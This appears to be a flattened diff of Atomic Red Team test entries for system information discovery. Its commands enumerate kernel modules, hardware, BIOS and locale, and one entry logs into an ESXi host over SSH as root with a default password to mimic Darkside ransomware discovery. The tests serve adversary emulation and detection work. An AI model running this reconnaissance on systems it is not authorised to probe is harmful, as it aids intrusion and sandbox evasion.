+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"description"],"type":"String","value":"Enumerate kernel modules installed 3 different ways. Upon successful execution stdout will display kernel modules installed on host 2 times, followed by list of modules matching 'vmw' if present.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"name"],"type":"String","value":"Linux List Kernel Modules"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"auto_generated_guid"],"type":"String","value":"034fe21c-3186-49dd-8d5d-128b35f181c7"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"executor","command"],"type":"String","value":"lsmod\nkmod list\ngrep vmw /proc/modules\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"description"],"type":"String","value":"Enumerate kernel modules loaded. Upon successful execution stdout will display kernel modules loaded, followed by list of modules matching 'vmm' if present.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"name"],"type":"String","value":"FreeBSD List Kernel Modules"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"auto_generated_guid"],"type":"String","value":"4947897f-643a-4b75-b3f5-bed6885749f6"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"executor","command"],"type":"String","value":"kldstat\nkldstat | grep vmm\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",25,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"description"],"type":"String","value":"Identify system information with the WMI command-line (WMIC) utility. Upon execution, various system information will be displayed, including: OS, CPU, GPU, and disk drive names; memory capacity; display resolution; and baseboard, BIOS, and GPU driver products/versions.\nhttps://nwgat.ninja/getting-system-information-with-wmic-on-windows/\nElements of this test were observed in the wild used by Aurora Stealer in late 2022 and early 2023, as highlighted in public reporting:\nhttps://blog.sekoia.io/aurora-a-rising-stealer-flying-under-the-radar\nhttps://blog.cyble.com/2023/01/18/aurora-a-stealer-using-shapeshifting-tactics/\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"name"],"type":"String","value":"System Information Discovery with WMIC"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"auto_generated_guid"],"type":"String","value":"8851b73a-3624-4bf7-8704-aa312411565c"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"executor","command"],"type":"String","value":"wmic cpu get name\nwmic MEMPHYSICAL get MaxCapacity\nwmic baseboard get product\nwmic baseboard get version\nwmic bios get SMBIOSBIOSVersion\nwmic path win32_VideoController get name\nwmic path win32_VideoController get DriverVersion\nwmic path win32_VideoController get VideoModeDescription\nwmic OS get Caption,OSArchitecture,Version\nwmic DISKDRIVE get Caption\nGet-WmiObject win32_bios\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",26,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"description"],"type":"String","value":"The script gathernetworkinfo.vbs is employed to collect system information such as the operating system, DNS details, firewall configuration, etc. Outputs are stored in c:\\Windows\\System32\\config or c:\\Windows\\System32\\reg. https://www.verboon.info/2011/06/the-gathernetworkinfo-vbs-script/\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"name"],"type":"String","value":"System Information Discovery"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"auto_generated_guid"],"type":"String","value":"4060ee98-01ae-4c8e-8aad-af8300519cc7"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"executor","command"],"type":"String","value":"wscript.exe C:\\Windows\\System32\\gatherNetworkInfo.vbs\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"executor","elevation_required"],"type":"Boolean","value":true}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",27,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"description"],"type":"String","value":"Looks up country code configured in the registry, likely geofence. Upon execution, country code info will be displayed.\n- https://tria.ge/210111-eaz8mqhgh6/behavioral1\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"name"],"type":"String","value":"Check computer location"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"auto_generated_guid"],"type":"String","value":"96be6002-9200-47db-94cb-c3e27de1cb36"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"executor","command"],"type":"String","value":"reg query \"HKEY_CURRENT_USER\\Control Panel\\International\\Geo\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",28,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"description"],"type":"String","value":"Looks up for BIOS information in the registry. BIOS information is often read in order to detect sandboxing environments.  Upon execution, BIOS information will be displayed.\n- https://tria.ge/210111-eaz8mqhgh6/behavioral1\n- https://evasions.checkpoint.com/techniques/registry.html\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"name"],"type":"String","value":"BIOS Information Discovery through Registry"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"auto_generated_guid"],"type":"String","value":"f2f91612-d904-49d7-87c2-6c165d23bead"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"executor","command"],"type":"String","value":"reg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v SystemBiosVersion\nreg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v VideoBiosVersion\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",29,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30],"type":"Hashtable","value":8}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"executor","command"],"type":"String","value":"echo \"\" | \"#{plink_file}\" \"#{vm_host}\" -ssh  -l \"#{vm_user}\" -pw \"#{vm_pass}\" -m \"#{cli_script}\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"name"],"type":"String","value":"ESXi - VM Discovery using ESXCLI"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments"],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_user"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_user","description"],"type":"String","value":"Specify the privilege user account on ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_user","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_user","default"],"type":"String","value":"root"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","cli_script"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","cli_script","description"],"type":"String","value":"Path to file with discovery commands"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","cli_script","type"],"type":"String","value":"path"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","cli_script","default"],"type":"String","value":"PathToAtomicsFolder\\T1082\\src\\esx_vmdiscovery.txt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","plink_file"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","plink_file","description"],"type":"String","value":"Path to Plink"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","plink_file","type"],"type":"String","value":"path"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","plink_file","default"],"type":"String","value":"PathToAtomicsFolder\\..\\ExternalPayloads\\plink.exe"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_host"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_host","description"],"type":"String","value":"Specify the host name or IP of the ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_host","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_host","default"],"type":"String","value":"atomic.local"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_pass"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_pass","description"],"type":"String","value":"Specify the privilege user password on ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_pass","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"input_arguments","vm_pass","default"],"type":"String","value":"pass"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"description"],"type":"String","value":"An adversary will using ESXCLI to enumerate the Virtual Machines on the host prior to executing power off routine.\n[Reference](https://www.crowdstrike.com/blog/hypervisor-jackpotting-ecrime-actors-increase-targeting-of-esxi-servers/)\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependency_executor_name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"auto_generated_guid"],"type":"String","value":"2040405c-eea6-4c1c-aef3-c2acc430fac9"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependencies"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependencies",0],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependencies",0,"description"],"type":"String","value":"Check if plink is available.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependencies",0,"prereq_command"],"type":"String","value":"if (Test-Path \"#{plink_file}\") {exit 0} else {exit 1}\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",30,"dependencies",0,"get_prereq_command"],"type":"String","value":"New-Item -Type Directory \"PathToAtomicsFolder\\..\\ExternalPayloads\\\" -ErrorAction Ignore -Force | Out-Null\nInvoke-WebRequest \"https://the.earth.li/~sgtatham/putty/latest/w64/plink.exe\" -OutFile \"#{plink_file}\" -UseBasicParsing\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31],"type":"Hashtable","value":8}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"executor","command"],"type":"String","value":"echo \"\" | \"#{plink_file}\" \"#{vm_host}\" -ssh  -l \"#{vm_user}\" -pw \"#{vm_pass}\" -m \"#{cli_script}\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"name"],"type":"String","value":"ESXi - Darkside system information discovery"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments"],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_user"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_user","description"],"type":"String","value":"Specify the privilege user account on ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_user","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_user","default"],"type":"String","value":"root"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","cli_script"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","cli_script","description"],"type":"String","value":"Path to file containing darkside ransomware discovery commands"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","cli_script","type"],"type":"String","value":"path"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","cli_script","default"],"type":"String","value":"PathToAtomicsFolder\\T1082\\src\\esx_darkside_discovery.txt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","plink_file"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","plink_file","description"],"type":"String","value":"Path to Plink"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","plink_file","type"],"type":"String","value":"path"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","plink_file","default"],"type":"String","value":"PathToAtomicsFolder\\..\\ExternalPayloads\\plink.exe"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_host"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_host","description"],"type":"String","value":"Specify the host name or IP of the ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_host","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_host","default"],"type":"String","value":"atomic.local"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_pass"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_pass","description"],"type":"String","value":"Specify the privilege user password on ESXi Server"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_pass","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"input_arguments","vm_pass","default"],"type":"String","value":"pass"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"description"],"type":"String","value":"Darkside ransomware utilises various ESXCLI commands to obtain information about the ESXi Host.\n[Reference](https://www.trendmicro.com/en_ph/research/21/e/darkside-linux-vms-targeted.html)\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependency_executor_name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"auto_generated_guid"],"type":"String","value":"f89812e5-67d1-4f49-86fa-cbc6609ea86a"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependencies"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependencies",0],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependencies",0,"description"],"type":"String","value":"Check if plink is available.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependencies",0,"prereq_command"],"type":"String","value":"if (Test-Path \"#{plink_file}\") {exit 0} else {exit 1}\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",31,"dependencies",0,"get_prereq_command"],"type":"String","value":"New-Item -Type Directory \"PathToAtomicsFolder\\..\\ExternalPayloads\\\" -ErrorAction Ignore -Force | Out-Null\nInvoke-WebRequest \"https://the.earth.li/~sgtatham/putty/latest/w64/plink.exe\" -OutFile \"#{plink_file}\" -UseBasicParsing\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"description"],"type":"String","value":"Gets the macOS hardware information, which can be used to determine whether the target macOS host is running on a physical or virtual machine. sysctl can be used to gather interesting macOS host data, including hardware information, memory size, logical cpu information, etc."}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"name"],"type":"String","value":"sysctl to gather macOS hardware info"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"auto_generated_guid"],"type":"String","value":"c8d40da9-31bd-47da-a497-11ea55d1ef6c"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"executor","command"],"type":"String","value":"sysctl -n hw.model"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",32,"supported_platforms",0],"type":"String","value":"macos"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"description"],"type":"String","value":"operating system discovery using get-ciminstance\nhttps://petri.com/getting-operating-system-information-powershell/"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"name"],"type":"String","value":"operating system discovery "}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"auto_generated_guid"],"type":"String","value":"70e13ef4-5a74-47e4-9d16-760b41b0e2db"}
